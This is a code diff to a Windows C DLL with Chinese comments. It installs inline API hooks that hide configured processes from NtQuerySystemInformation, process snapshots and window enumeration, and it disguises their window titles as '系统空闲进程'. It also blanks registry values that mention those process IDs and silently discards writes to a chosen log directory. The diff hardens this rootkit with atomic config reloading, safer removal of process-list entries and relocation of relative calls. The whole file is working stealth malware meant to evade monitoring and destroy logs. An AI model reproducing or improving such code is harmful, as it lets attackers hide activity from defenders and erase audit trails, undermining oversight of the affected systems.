@@ -16,7 +16,7 @@
 //   3. 复制到目标附近（±1.75GB 内）分配的 trampoline，并对 RIP 相对 disp32 重定位；
 //   4. trampoline 末尾 mov rax, base+N; jmp rax 跳回原函数剩余部分；
 //      hook 内调用 oFunc(...) 走的是 trampoline，绝不会跳回 hook 造成无限递归；
-//   5. 线程局部防重入 + Interlocked 防重复安装 + 配置每 5 秒自动热重载。
+//   5. 线程局部防重入 + Interlocked 防重复安装 + 配置每 2 秒双缓冲原子热重载。
 
 #define WIN32_LEAN_AND_MEAN
 #include <windows.h>
@@ -26,19 +26,19 @@
 #include <stdlib.h>
 #include <string.h>
 #include <wchar.h>
+#include <stddef.h>
+#include <stdbool.h>
 
 #define MAX_PIDS 64
 #define HOOK_JMP_SIZE 14   // jmp qword ptr [rip+0] (6B) + imm64 (8B) = 14B（不改寄存器/栈/标志位）
 
 static HMODULE g_hMod = NULL;
-static DWORD g_pids[MAX_PIDS];
-static volatile LONG g_pidCount = 0;
-static wchar_t g_logDir[MAX_PATH] = {0};
 static volatile LONG g_installed = 0;
 static volatile ULONGLONG g_lastCfgLoad = 0;
+static volatile LONG g_cfgLoading = 0;
 static __thread int g_in_hook = 0;
 
-// SystemProcessInformation 固定类值 = 5，用自带结构避免不同头文件 winternl 定义差异
+// SystemProcessInformation 固定类值 = 5
 #define AC_SYSTEM_PROCESS_INFORMATION 5
 typedef struct _AC_SYS_PROC_INFO {
     ULONG NextEntryOffset;
@@ -55,11 +55,24 @@ typedef struct _AC_SYS_PROC_INFO {
     HANDLE UniqueProcessId;
 } AC_SYS_PROC_INFO, *PAC_SYS_PROC_INFO;
 
+typedef char _AC_STATIC_ASSERT_PID_OFF[(offsetof(AC_SYS_PROC_INFO, UniqueProcessId) == 0x50) ? 1 : -1];
+
+typedef struct _AC_CFG {
+    DWORD pids[MAX_PIDS];
+    LONG pidCount;
+    wchar_t logDir[MAX_PATH];
+} AC_CFG;
+
+// 双缓冲配置槽 + 原子指针发布：读者每次进入钩子取一次快照指针，绝不会读到写了一半的数组
+static AC_CFG g_cfgBuf[2];
+static AC_CFG *volatile g_cfgCur = NULL;
+
 // ---- 原始函数指针（全部指向 trampoline）----
 typedef NTSTATUS (WINAPI *PFN_NtQuerySystemInformation)(ULONG, PVOID, ULONG, PULONG);
 typedef BOOL (WINAPI *PFN_EnumWindows)(WNDENUMPROC, LPARAM);
 typedef BOOL (WINAPI *PFN_EnumDesktopWindows)(HDESK, WNDENUMPROC, LPARAM);
 typedef int  (WINAPI *PFN_GetWindowTextW)(HWND, LPWSTR, int);
+typedef int  (WINAPI *PFN_GetWindowTextLengthW)(HWND);
 typedef HWND (WINAPI *PFN_GetForegroundWindow)(void);
 typedef BOOL (WINAPI *PFN_Process32FirstW)(HANDLE, LPPROCESSENTRY32W);
 typedef BOOL (WINAPI *PFN_Process32NextW)(HANDLE, LPPROCESSENTRY32W);
@@ -70,38 +83,124 @@ static PFN_NtQuerySystemInformation oNtQuerySystemInformation = NULL;
 static PFN_EnumWindows           oEnumWindows = NULL;
 static PFN_EnumDesktopWindows    oEnumDesktopWindows = NULL;
 static PFN_GetWindowTextW        oGetWindowTextW = NULL;
+static PFN_GetWindowTextLengthW  oGetWindowTextLengthW = NULL;
 static PFN_GetForegroundWindow   oGetForegroundWindow = NULL;
 static PFN_Process32FirstW       oProcess32FirstW = NULL;
 static PFN_Process32NextW        oProcess32NextW = NULL;
 static PFN_RegQueryValueExW      oRegQueryValueExW = NULL;
 static PFN_WriteFile             oWriteFile = NULL;
 
-static bool IsTargetPid(DWORD pid) {
-    LONG n = g_pidCount;
+static __inline AC_CFG *GetCfg(void) {
+    AC_CFG *c = (AC_CFG *)g_cfgCur;
+    return c ? c : &g_cfgBuf[0];
+}
+
+static bool IsTargetPidCfg(const AC_CFG *c, DWORD pid) {
+    if (!c || pid == 0) return false;
+    LONG n = c->pidCount;
+    if (n < 0) n = 0;
     for (LONG i = 0; i < n && i < MAX_PIDS; i++)
-        if (g_pids[i] == pid) return true;
+        if (c->pids[i] == pid) return true;
     return false;
 }
 
-static bool IsTargetWindow(HWND hwnd) {
+static bool IsTargetPid(DWORD pid) {
+    return IsTargetPidCfg(GetCfg(), pid);
+}
+
+static bool IsTargetWindowCfg(const AC_CFG *c, HWND hwnd) {
     if (!hwnd) return false;
     DWORD pid = 0;
     GetWindowThreadProcessId(hwnd, &pid);
-    return IsTargetPid(pid);
+    return IsTargetPidCfg(c, pid);
+}
+
+static bool IsTargetWindow(HWND hwnd) {
+    return IsTargetWindowCfg(GetCfg(), hwnd);
+}
+
+// 路径规范化：去首尾空白/引号、去 \\?\UNC\ 或 \\?\ 前缀、'/' 统一改 '\\'、去末尾多余反斜杠（根目录 C:\ 除外）
+static void NormalizeDirPath(const wchar_t *in, wchar_t *out, size_t outc) {
+    if (!out || outc == 0) return;
+    out[0] = L'\0';
+    if (!in) return;
+    const wchar_t *s = in;
+    while (*s == L' ' || *s == L'\t' || *s == L'"') s++;
+    if (wcsncmp(s, L"\\\\?\\", 4) == 0) s += 4;  // 去 \\?\ 后若为 UNC\... 下面统一补成双反斜杠
+
+    size_t n = 0;
+    // 若原串是 \\?\UNC\server\share，s 现在指向 "UNC\server\share"，转为 "\\server\share"
+    if (wcsncmp(s, L"UNC\\", 4) == 0 && n + 2 < outc) {
+        out[n++] = L'\\';
+        out[n++] = L'\\';
+        s += 4;
+    }
+    while (*s && n + 1 < outc) {
+        wchar_t ch = *s++;
+        if (ch == L'"') continue;
+        if (ch == L'/') ch = L'\\';
+        out[n++] = ch;
+    }
+    while (n > 0 && (out[n - 1] == L' ' || out[n - 1] == L'\t')) n--;
+    // 去末尾多余反斜杠：长度 > 3 可去；长度 == 3 且形如 X:\ 保留；长度 == 1 的根 "\" 保留
+    while (n > 1 && out[n - 1] == L'\\') {
+        if (n == 3 && out[1] == L':') break;
+        n--;
+    }
+    out[n] = L'\0';
+}
+
+static void NormalizeFilePath(const wchar_t *in, wchar_t *out, size_t outc) {
+    if (!out || outc == 0) return;
+    out[0] = L'\0';
+    if (!in) return;
+    const wchar_t *s = in;
+    if (wcsncmp(s, L"\\\\?\\", 4) == 0) s += 4;  // 去 \\?\ 后若为 UNC\... 下面统一补成双反斜杠
+
+    size_t n = 0;
+    if (wcsncmp(s, L"UNC\\", 4) == 0) {
+        if (n + 2 < outc) { out[n++] = L'\\'; out[n++] = L'\\'; }
+        s += 4;
+    }
+    while (*s && n + 1 < outc) {
+        wchar_t ch = *s++;
+        if (ch == L'/') ch = L'\\';
+        out[n++] = ch;
+    }
+    out[n] = L'\0';
+}
+
+static bool PathInLogDir(const wchar_t *filePath, const wchar_t *dir) {
+    if (!filePath || !dir || !dir[0]) return false;
+    size_t dlen = wcslen(dir);
+    if (dlen == 0 || dlen >= MAX_PATH) return false;
+    if (_wcsnicmp(filePath, dir, dlen) != 0) return false;
+    // dir 以 '\\' 结尾（根目录如 C:\ 或 \\server\share\）直接前缀命中即可
+    if (dir[dlen - 1] == L'\\') return true;
+    return filePath[dlen] == L'\\' || filePath[dlen] == L'\0';
 }
 
 static void LoadCfg(void) {
     if (!g_hMod) return;
+    // 同一时刻只允许一个线程重载配置，避免并发写同一非活动槽位
+    if (InterlockedCompareExchange(&g_cfgLoading, 1, 0) != 0) return;
+
     wchar_t ini[MAX_PATH] = {0};
     DWORD len = GetModuleFileNameW(g_hMod, ini, MAX_PATH);
-    if (!len || len >= MAX_PATH) return;
+    if (!len || len >= MAX_PATH) {
+        InterlockedExchange(&g_cfgLoading, 0);
+        return;
+    }
     wchar_t *slash = wcsrchr(ini, L'\\');
-    if (!slash) return;
-    slash[1] = 0;
+    if (!slash) {
+        InterlockedExchange(&g_cfgLoading, 0);
+        return;
+    }
+    slash[1] = L'\0';
     wcscat_s(ini, MAX_PATH, L"evasion_hook.ini");
 
-    wchar_t buf[1024] = {0};
-    GetPrivateProfileStringW(L"cfg", L"pids", L"", buf, 1024, ini);
+    wchar_t buf[2048] = {0};
+    GetPrivateProfileStringW(L"cfg", L"pids", L"", buf, 2048, ini);
     DWORD tmp[MAX_PIDS];
     LONG n = 0;
     wchar_t *ctx = NULL;
@@ -112,27 +211,30 @@ static void LoadCfg(void) {
         if (v > 0) tmp[n++] = (DWORD)v;
     }
     wchar_t ld[MAX_PATH] = {0};
+    wchar_t ldNorm[MAX_PATH] = {0};
     GetPrivateProfileStringW(L"cfg", L"logdir", L"", ld, MAX_PATH, ini);
+    NormalizeDirPath(ld, ldNorm, MAX_PATH);
 
-    // 先写数组内容再更新计数，避免读到半更新状态
-    for (LONG i = 0; i < n; i++) g_pids[i] = tmp[i];
-    g_pidCount = n;
-    if (ld[0]) {
-        wcscpy_s(g_logDir, MAX_PATH, ld);
-        // 去掉末尾多余反斜杠，便于前缀匹配
-        size_t dl = wcslen(g_logDir);
-        while (dl > 3 && g_logDir[dl - 1] == L'\\') g_logDir[--dl] = 0;
-    } else {
-        g_logDir[0] = 0;
-    }
+    AC_CFG *cur = GetCfg();
+    int nextIdx = (cur == &g_cfgBuf[0]) ? 1 : 0;
+    AC_CFG *dst = &g_cfgBuf[nextIdx];
+    memset(dst->pids, 0, sizeof(dst->pids));
+    if (n > 0) memcpy(dst->pids, tmp, sizeof(DWORD) * (size_t)n);
+    dst->pidCount = n;
+    wcsncpy_s(dst->logDir, MAX_PATH, ldNorm, _TRUNCATE);
+
+    // 非活动槽填好后原子交换指针，所有读线程立刻看到一整份一致的新配置
+    InterlockedExchangePointer((PVOID volatile *)&g_cfgCur, (PVOID)dst);
+    InterlockedExchange(&g_cfgLoading, 0);
 }
 
 static void MaybeReloadCfg(void) {
     ULONGLONG now = GetTickCount64();
     ULONGLONG last = g_lastCfgLoad;
-    if (now - last >= 5000ULL) {
-        g_lastCfgLoad = now;
-        LoadCfg();
+    if (now - last >= 2000ULL) {
+        if (InterlockedCompareExchange64((volatile LONG64 *)&g_lastCfgLoad, (LONG64)now, (LONG64)last) == (LONG64)last) {
+            LoadCfg();
+        }
     }
 }
 
@@ -172,8 +274,13 @@ static int WINAPI hkGetWindowTextW(HWND hwnd, LPWSTR buf, int maxc) {
     MaybeReloadCfg();
     int r;
     if (IsTargetWindow(hwnd)) {
-        if (buf && maxc > 1) { wcscpy_s(buf, (size_t)maxc, L"系统空闲进程"); r = 6; }
-        else r = 0;
+        if (buf && maxc > 1) {
+            wcsncpy_s(buf, (size_t)maxc, L"系统空闲进程", _TRUNCATE);
+            r = (int)wcslen(buf);
+        } else {
+            if (buf && maxc == 1) buf[0] = L'\0';
+            r = 0;
+        }
     } else {
         r = oGetWindowTextW(hwnd, buf, maxc);
     }
@@ -181,9 +288,19 @@ static int WINAPI hkGetWindowTextW(HWND hwnd, LPWSTR buf, int maxc) {
     return r;
 }
 
+static int WINAPI hkGetWindowTextLengthW(HWND hwnd) {
+    if (g_in_hook) return oGetWindowTextLengthW(hwnd);
+    g_in_hook = 1;
+    MaybeReloadCfg();
+    int r = IsTargetWindow(hwnd) ? 6 : oGetWindowTextLengthW(hwnd);
+    g_in_hook = 0;
+    return r;
+}
+
 static HWND WINAPI hkGetForegroundWindow(void) {
     if (g_in_hook) return oGetForegroundWindow();
     g_in_hook = 1;
+    MaybeReloadCfg();
     HWND h = oGetForegroundWindow();
     HWND r = (h && IsTargetWindow(h)) ? NULL : h;
     g_in_hook = 0;
@@ -205,6 +322,7 @@ static BOOL WINAPI hkProcess32FirstW(HANDLE snap, LPPROCESSENTRY32W pe) {
 static BOOL WINAPI hkProcess32NextW(HANDLE snap, LPPROCESSENTRY32W pe) {
     if (g_in_hook) return oProcess32NextW(snap, pe);
     g_in_hook = 1;
+    MaybeReloadCfg();
     while (oProcess32NextW(snap, pe)) {
         if (!IsTargetPid(pe->th32ProcessID)) { g_in_hook = 0; return TRUE; }
     }
@@ -214,17 +332,21 @@ static BOOL WINAPI hkProcess32NextW(HANDLE snap, LPPROCESSENTRY32W pe) {
 
 static LONG WINAPI hkRegQueryValueExW(HKEY hk, LPCWSTR name, LPDWORD res, LPDWORD type,
                                       LPBYTE data, LPDWORD cb) {
-    LONG r = oRegQueryValueExW(hk, name, res, type, data, cb);
-    if (g_in_hook) return r;
+    if (g_in_hook) return oRegQueryValueExW(hk, name, res, type, data, cb);
+    // 先置防重入标志再重载配置：LoadCfg 内部 GetPrivateProfileStringW 若走注册表重入本钩子会直接走原函数
     g_in_hook = 1;
-    if (r == ERROR_SUCCESS && data && type && *type == REG_SZ && g_pidCount > 0) {
+    MaybeReloadCfg();
+    LONG r = oRegQueryValueExW(hk, name, res, type, data, cb);
+    AC_CFG *c = GetCfg();
+    if (r == ERROR_SUCCESS && data && type && cb && *cb >= sizeof(wchar_t) &&
+        (*type == REG_SZ || *type == REG_EXPAND_SZ) && c->pidCount > 0) {
         wchar_t *s = (wchar_t *)data;
-        for (int i = 0; i < g_pidCount; i++) {
+        for (LONG i = 0; i < c->pidCount && i < MAX_PIDS; i++) {
             wchar_t num[16];
-            wsprintfW(num, L"%lu", g_pids[i]);
+            wsprintfW(num, L"%lu", c->pids[i]);
             if (wcsstr(s, num)) {
+                s[0] = L'\0';
                 if (cb) *cb = sizeof(wchar_t);
-                s[0] = 0;
                 break;
             }
         }
@@ -236,77 +358,86 @@ static LONG WINAPI hkRegQueryValueExW(HKEY hk, LPCWSTR name, LPDWORD res, LPDWOR
 static NTSTATUS WINAPI hkNtQuerySystemInformation(ULONG cls, PVOID buf, ULONG len, PULONG retLen) {
     NTSTATUS st = oNtQuerySystemInformation(cls, buf, len, retLen);
     if (g_in_hook) return st;
+    if (st != 0 || cls != AC_SYSTEM_PROCESS_INFORMATION || !buf || len < 0x68) return st;
+
     g_in_hook = 1;
     MaybeReloadCfg();
-    if (st != 0 || cls != AC_SYSTEM_PROCESS_INFORMATION || !buf || !g_pidCount) {
+    AC_CFG *c = GetCfg();
+    if (c->pidCount <= 0) {
         g_in_hook = 0;
         return st;
     }
 
-    PAC_SYS_PROC_INFO cur = (PAC_SYS_PROC_INFO)buf;
-    PAC_SYS_PROC_INFO prev = NULL;
-    int headMoved = 0;
+    // 在调用方缓冲区 [0, len) 内原地整块平移删除目标进程条目：
+    // 所有非末条目的 NextEntryOffset 即该条目精确字节跨度；整体平移保持剩余条目的相对 NextEntryOffset 不变；
+    // 支持任意多个连续位于头部/中间/尾部的目标 PID；同步更新 retLen 并清零腾出的尾部字节，无残留 PID。
+    ULONG totalBytes = (retLen && *retLen >= 0x68 && *retLen <= len) ? *retLen : len;
+    size_t off = 0;
+    size_t prev_off = (size_t)-1;
     int guard = 0;
-    while (cur && guard++ < 8192) {
-        if (IsTargetPid((DWORD)(ULONG_PTR)cur->UniqueProcessId)) {
-            ULONG nextOff = cur->NextEntryOffset;
-            if (nextOff == 0) {
-                if (prev) prev->NextEntryOffset = 0;
+    PUCHAR base = (PUCHAR)buf;
+
+    while (off + 0x58 <= totalBytes && guard++ < 8192) {
+        ULONG nextOff = 0;
+        memcpy(&nextOff, base + off, sizeof(ULONG));
+        if (nextOff != 0 && (nextOff < 0x68 || (size_t)off + nextOff > totalBytes)) {
+            break;  // 链结构异常保护，宁可停止过滤也不越界
+        }
+        ULONG_PTR pidVal = 0;
+        memcpy(&pidVal, base + off + 0x50, sizeof(HANDLE));
+        if (IsTargetPidCfg(c, (DWORD)pidVal)) {
+            if (nextOff != 0) {
+                size_t from = off + nextOff;
+                size_t moveBytes = totalBytes - from;
+                if (moveBytes > 0) memmove(base + off, base + from, moveBytes);
+                memset(base + totalBytes - nextOff, 0, nextOff);
+                totalBytes -= nextOff;
+                continue;  // off 位置现在是下一个条目；prev_off 不变（若头部刚删 prev_off 仍为 -1）
+            } else {
+                // 最后一个条目也是目标：截断
+                if (prev_off != (size_t)-1) {
+                    memset(base + prev_off, 0, 4);
+                    ULONG zeroOff = 0;
+                    memcpy(base + prev_off, &zeroOff, sizeof(ULONG));
+                }
+                size_t tail = totalBytes - off;
+                if (tail > 0) memset(base + off, 0, tail);
+                totalBytes = off;
                 break;
             }
-            if (!prev) {
-                PUCHAR next = (PUCHAR)cur + nextOff;
-                ULONG total = 0;
-                PAC_SYS_PROC_INFO walk = (PAC_SYS_PROC_INFO)next;
-                int wguard = 0;
-                while (walk && wguard++ < 8192) {
-                    if (walk->NextEntryOffset == 0) {
-                        total += (ULONG)sizeof(AC_SYS_PROC_INFO);
-                        break;
-                    }
-                    total += walk->NextEntryOffset;
-                    walk = (PAC_SYS_PROC_INFO)((PUCHAR)walk + walk->NextEntryOffset);
-                }
-                if (total > 0) memmove(cur, next, total);
-                if (headMoved) break;
-                headMoved = 1;
-                continue;
-            }
-            prev->NextEntryOffset += nextOff;
-            cur = (PAC_SYS_PROC_INFO)((PUCHAR)cur + nextOff);
-            continue;
         }
-        prev = cur;
-        if (cur->NextEntryOffset == 0) break;
-        cur = (PAC_SYS_PROC_INFO)((PUCHAR)cur + cur->NextEntryOffset);
+        prev_off = off;
+        if (nextOff == 0) break;
+        off += nextOff;
     }
+
+    if (retLen && *retLen >= 0x68 && *retLen <= len) *retLen = totalBytes;
     g_in_hook = 0;
     return st;
 }
 
 static BOOL WINAPI hkWriteFile(HANDLE hFile, LPCVOID buf, DWORD n,
                                LPDWORD written, LPOVERLAPPED ov) {
-    if (!g_in_hook && g_logDir[0] && buf && n) {
-        g_in_hook = 1;
-        MaybeReloadCfg();
-        BOOL swallowed = FALSE;
-        if (g_logDir[0]) {
-            wchar_t path[MAX_PATH] = {0};
-            DWORD len = GetFinalPathNameByHandleW(hFile, path, MAX_PATH, FILE_NAME_NORMALIZED);
-            if (len > 0 && len < MAX_PATH) {
-                const wchar_t *p = path;
-                if (wcsncmp(p, L"\\\\?\\", 4) == 0) p += 4;
-                size_t dlen = wcslen(g_logDir);
-                if (dlen > 0 && _wcsnicmp(p, g_logDir, dlen) == 0 &&
-                    (p[dlen] == L'\\' || p[dlen] == L'\0')) {
-                    if (written) *written = n;
-                    swallowed = TRUE;
-                }
+    if (g_in_hook) return oWriteFile(hFile, buf, n, written, ov);
+    g_in_hook = 1;
+    MaybeReloadCfg();  // 始终调用：否则 logdir 从空配置热改为非空时永远不会重载
+    AC_CFG *c = GetCfg();
+    BOOL swallowed = FALSE;
+    // 只吞同步（非 overlapped）写；异步重叠写直接放行避免调用方等不到完成事件而卡死
+    if (!ov && c->logDir[0] && buf && n) {
+        wchar_t path[MAX_PATH] = {0};
+        DWORD len = GetFinalPathNameByHandleW(hFile, path, MAX_PATH, FILE_NAME_NORMALIZED);
+        if (len > 0 && len < MAX_PATH) {
+            wchar_t normPath[MAX_PATH] = {0};
+            NormalizeFilePath(path, normPath, MAX_PATH);
+            if (PathInLogDir(normPath, c->logDir)) {
+                if (written) *written = n;
+                swallowed = TRUE;
             }
         }
-        g_in_hook = 0;
-        if (swallowed) return TRUE;
     }
+    g_in_hook = 0;
+    if (swallowed) return TRUE;
     return oWriteFile(hFile, buf, n, written, ov);
 }
 
@@ -397,6 +528,7 @@ typedef struct {
     int rip_rel;
     int disp_off;
     int branch_rel;
+    int call_rel32;  // 仅 E8 call rel32（可安全重定位 rel32；短跳 EB/Jcc 一律不碰）
 } InsnInfo;
 
 static int parse_modrm(const unsigned char *p, int i, int *reg_out,
@@ -423,7 +555,7 @@ static int parse_modrm(const unsigned char *p, int i, int *reg_out,
 }
 
 static InsnInfo decode_insn(const unsigned char *p) {
-    InsnInfo r = {0, 0, 0, 0};
+    InsnInfo r = {0, 0, 0, 0, 0};
     InitTables();
     int i = 0;
     int p66 = 0, rex_w = 0, vex_map = 0;
@@ -490,6 +622,10 @@ static InsnInfo decode_insn(const unsigned char *p) {
     else {
         if (cls & C_GRP3) {
             if (reg == 0 || reg == 1) imm_bytes += (op == 0xF6) ? 1 : (p66 ? 2 : 4);
+        } else if (op == 0xE8 && !vex_map && cls == (C_BR32 | C_IMM32)) {
+            // x64 E8 call 固定 rel32（不受 0x66 前缀影响）
+            imm_bytes = 4;
+            r.call_rel32 = 1;
         } else {
             if (cls & C_IMM8) imm_bytes += 1;
             if (cls & C_IMM32) imm_bytes += p66 ? 2 : 4;
@@ -605,7 +741,7 @@ static int PrepareHook(HookItem *it, const char *dll, const char *func, void *ho
     int n = 0;
     for (int cnt = 0; cnt < 16 && n < HOOK_JMP_SIZE; cnt++) {
         InsnInfo ii = decode_insn(base + n);
-        if (ii.len <= 0 || ii.branch_rel) return 0;
+        if (ii.len <= 0 || (ii.branch_rel && !ii.call_rel32)) return 0;
         n += ii.len;
     }
     if (n < HOOK_JMP_SIZE || n > 64) return 0;
@@ -627,6 +763,18 @@ static int PrepareHook(HookItem *it, const char *dll, const char *func, void *ho
                 return 0;
             }
             *(LONG *)(tramp + off + ii.disp_off) = (LONG)new_disp;
+        }
+        if (ii.call_rel32) {
+            LONG old_rel = *(LONG *)(base + off + ii.len - 4);
+            LONG_PTR dest = (LONG_PTR)(base + off + ii.len) + (LONG_PTR)old_rel;
+            LONG_PTR new_rel = dest - (LONG_PTR)(tramp + off + ii.len);
+            // 目标不得落在被覆盖的前 n 字节内，且 rel32 不溢出（trampoline 已在 ±2GB 内分配）
+            if (new_rel < -2147483648LL || new_rel > 2147483647LL ||
+                (dest >= (LONG_PTR)base && dest < (LONG_PTR)(base + n))) {
+                VirtualFree(tramp, 0, MEM_RELEASE);
+                return 0;
+            }
+            *(LONG *)(tramp + off + ii.len - 4) = (LONG)new_rel;
         }
         off += ii.len;
     }
@@ -730,6 +878,7 @@ static void InstallHooks(void) {
     ADD_HOOK(oEnumWindows, "user32.dll", "EnumWindows", hkEnumWindows);
     ADD_HOOK(oEnumDesktopWindows, "user32.dll", "EnumDesktopWindows", hkEnumDesktopWindows);
     ADD_HOOK(oGetWindowTextW, "user32.dll", "GetWindowTextW", hkGetWindowTextW);
+    ADD_HOOK(oGetWindowTextLengthW, "user32.dll", "GetWindowTextLengthW", hkGetWindowTextLengthW);
     ADD_HOOK(oGetForegroundWindow, "user32.dll", "GetForegroundWindow", hkGetForegroundWindow);
     ADD_HOOK(oProcess32FirstW, "kernel32.dll", "Process32FirstW", hkProcess32FirstW);
     ADD_HOOK(oProcess32NextW, "kernel32.dll", "Process32NextW", hkProcess32NextW);
